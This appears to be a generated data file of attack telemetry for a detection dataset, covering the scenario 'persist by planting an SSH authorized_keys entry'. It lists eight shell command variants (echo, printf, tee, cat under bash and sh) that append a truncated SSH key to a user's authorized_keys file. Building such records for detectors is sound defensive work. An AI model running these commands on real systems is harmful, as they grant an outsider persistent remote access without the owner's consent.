@@ -1,0 +1,108 @@
+{
+  "category": "attack:A03_authorized_keys",
+  "kind": "attack",
+  "profile": null,
+  "scenario": "A03_authorized_keys",
+  "description": "persist by planting an SSH authorized_keys entry",
+  "model": "huihui_ai/qwen2.5-coder-abliterate:7b",
+  "prompt_version": 1,
+  "generated_at": "2026-12-31T18:10:48Z",
+  "entries": [
+    {
+      "role": "write",
+      "exe": "/bin/bash",
+      "cmdline": "echo 'ssh-rsa AAAAB3NzaC1yc2EAAAADAQABAAABAQC6...' >> {HOME}/.ssh/authorized_keys",
+      "path": "{HOME}/.ssh/authorized_keys",
+      "op": "modify",
+      "tags": [
+        "ssh",
+        "authorized_keys",
+        "append"
+      ]
+    },
+    {
+      "role": "write",
+      "exe": "/bin/bash",
+      "cmdline": "printf 'ssh-rsa AAAAB3NzaC1yc2EAAAADAQABAAABAQC6...' >> {HOME}/.ssh/authorized_keys",
+      "path": "{HOME}/.ssh/authorized_keys",
+      "op": "modify",
+      "tags": [
+        "ssh",
+        "authorized_keys",
+        "printf"
+      ]
+    },
+    {
+      "role": "write",
+      "exe": "/bin/bash",
+      "cmdline": "tee -a {HOME}/.ssh/authorized_keys <<EOF ssh-rsa AAAAB3NzaC1yc2EAAAADAQABAAABAQC6... EOF",
+      "path": "{HOME}/.ssh/authorized_keys",
+      "op": "modify",
+      "tags": [
+        "ssh",
+        "authorized_keys",
+        "tee"
+      ]
+    },
+    {
+      "role": "write",
+      "exe": "/bin/bash",
+      "cmdline": "cat >> {HOME}/.ssh/authorized_keys <<EOF ssh-rsa AAAAB3NzaC1yc2EAAAADAQABAAABAQC6... EOF",
+      "path": "{HOME}/.ssh/authorized_keys",
+      "op": "modify",
+      "tags": [
+        "ssh",
+        "authorized_keys",
+        "cat"
+      ]
+    },
+    {
+      "role": "write",
+      "exe": "/bin/sh",
+      "cmdline": "echo 'ssh-rsa AAAAB3NzaC1yc2EAAAADAQABAAABAQC6...' >> {HOME}/.ssh/authorized_keys",
+      "path": "{HOME}/.ssh/authorized_keys",
+      "op": "modify",
+      "tags": [
+        "ssh",
+        "authorized_keys",
+        "append"
+      ]
+    },
+    {
+      "role": "write",
+      "exe": "/bin/sh",
+      "cmdline": "printf 'ssh-rsa AAAAB3NzaC1yc2EAAAADAQABAAABAQC6...' >> {HOME}/.ssh/authorized_keys",
+      "path": "{HOME}/.ssh/authorized_keys",
+      "op": "modify",
+      "tags": [
+        "ssh",
+        "authorized_keys",
+        "printf"
+      ]
+    },
+    {
+      "role": "write",
+      "exe": "/bin/sh",
+      "cmdline": "tee -a {HOME}/.ssh/authorized_keys <<EOF ssh-rsa AAAAB3NzaC1yc2EAAAADAQABAAABAQC6... EOF",
+      "path": "{HOME}/.ssh/authorized_keys",
+      "op": "modify",
+      "tags": [
+        "ssh",
+        "authorized_keys",
+        "tee"
+      ]
+    },
+    {
+      "role": "write",
+      "exe": "/bin/sh",
+      "cmdline": "cat >> {HOME}/.ssh/authorized_keys <<EOF ssh-rsa AAAAB3NzaC1yc2EAAAADAQABAAABAQC6... EOF",
+      "path": "{HOME}/.ssh/authorized_keys",
+      "op": "modify",
+      "tags": [
+        "ssh",
+        "authorized_keys",
+        "cat"
+      ]
+    }
+  ]
+}
